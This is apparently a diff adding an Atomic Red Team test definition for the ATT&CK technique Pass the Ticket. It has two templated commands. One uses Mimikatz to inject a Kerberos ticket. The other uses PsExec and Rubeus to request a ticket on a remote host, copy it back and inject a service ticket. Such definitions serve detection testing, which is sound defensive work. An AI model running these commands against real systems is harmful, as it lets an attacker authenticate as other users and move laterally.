@@ -1,0 +1,19 @@
+{
+  "ID": "T1550.003",
+  "Title": "Use Alternate Authentication Material: Pass the Ticket",
+  "Description": "Adversaries use stolen or forged Kerberos tickets to authenticate to systems as a user without needing that user's plaintext credentials.",
+  "atomic_tests": [
+    {
+      "title": "Mimikatz Kerberos Ticket Attack",
+      "auto_generated_guid": "dbf38128-7ba7-4776-bedf-cc2eed432098",
+      "description": "Uses Mimikatz's kerberos::ptt module to inject a Kerberos ticket file into the current session.",
+      "command": "\"#{mimikatz_exe}\" \"kerberos::ptt #{ticket}\"\n"
+    },
+    {
+      "title": "Rubeus Kerberos Pass The Ticket",
+      "auto_generated_guid": "a2fc4ec5-12c6-4fb4-b661-961f23f359cb",
+      "description": "Uses PsExec and Rubeus to request a TGT on a remote system, retrieve it locally, then use it to request and inject a service ticket.",
+      "command": "& \"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" -accepteula \\\\#{target} -w c:\\ -c \"PathToAtomicsFolder\\..\\ExternalPayloads\\rubeus.exe\" asktgt /user:#{user_name} /password:#{password} /domain:#{domain} /outfile:ticket.kirbi\nSet-Location \"PathToAtomicsFolder\\..\\ExternalPayloads\"\nMove-Item -Force \"\\\\#{target}\\c$\\ticket.kirbi\" ticket.kirbi\nWrite-Host \"Successfully retrieved TGT from '#{target}', now requesting a TGS from local\"\n& \"PathToAtomicsFolder\\..\\ExternalPayloads\\rubeus.exe\" asktgs /service:cifs/#{target} /ticket:ticket.kirbi /ptt\nRemove-Item \"PathToAtomicsFolder\\..\\ExternalPayloads\\ticket.kirbi\"\n& \"PathToAtomicsFolder\\..\\ExternalPayloads\\rubeus.exe\" purge"
+    }
+  ]
+}
